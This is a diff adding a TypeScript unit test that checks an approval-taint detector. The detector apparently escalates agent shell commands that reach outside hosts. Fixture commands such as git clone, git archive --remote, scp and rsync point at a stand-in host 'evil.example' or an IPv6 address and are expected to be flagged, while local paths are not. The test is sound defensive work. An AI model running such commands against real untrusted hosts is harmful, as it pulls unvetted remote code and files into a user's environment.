@@ -657,4 +657,55 @@ describe("approval taint hardening", () => {
     });
     expect(curlCookieJar.escalate).toBe(false);
   });
+
+  it("recognizes username-free Git and SCP SSH targets without flagging local paths", () => {
+    const ownerTexts = ["Check docs at https://safe.example"];
+    const deniedFingerprints = new Set<string>();
+    for (const command of [
+      "git clone evil.example:repo",
+      "git -C /tmp fetch evil.example:org/repo.git",
+      "git ls-remote evil.example:repo",
+      "git archive --remote=evil.example:repo HEAD",
+      "git archive --remote evil.example:repo HEAD",
+      "scp evil.example:file.txt .",
+      "rsync evil.example:dir/ .",
+    ]) {
+      const verdict = evaluateApprovalTaint({
+        kind: "command",
+        action: commandAction(command),
+        item: commandItem(),
+        ownerTexts,
+        deniedFingerprints,
+      });
+      expect(verdict.escalate, command).toBe(true);
+      expect(verdict.outsideOnlyTargets, command).toContain("evil.example");
+    }
+
+    const ipv6Clone = evaluateApprovalTaint({
+      kind: "command",
+      action: commandAction("git clone [2001:db8::1]:repo"),
+      item: commandItem(),
+      ownerTexts,
+      deniedFingerprints,
+    });
+    expect(ipv6Clone.escalate).toBe(true);
+    expect(ipv6Clone.outsideOnlyTargets).toContain("2001:db8::1");
+
+    // Local paths and non-remote git refs are not flagged as external hosts.
+    for (const benign of [
+      "git clone ./evil.example:repo",
+      "git show HEAD:src/app.ts",
+      "git show v1.0.sh:README.md",
+      "cat src/evil.example:notes.txt",
+    ]) {
+      const verdict = evaluateApprovalTaint({
+        kind: "command",
+        action: commandAction(benign),
+        item: commandItem(),
+        ownerTexts,
+        deniedFingerprints,
+      });
+      expect(verdict.escalate, benign).toBe(false);
+    }
+  });
 });
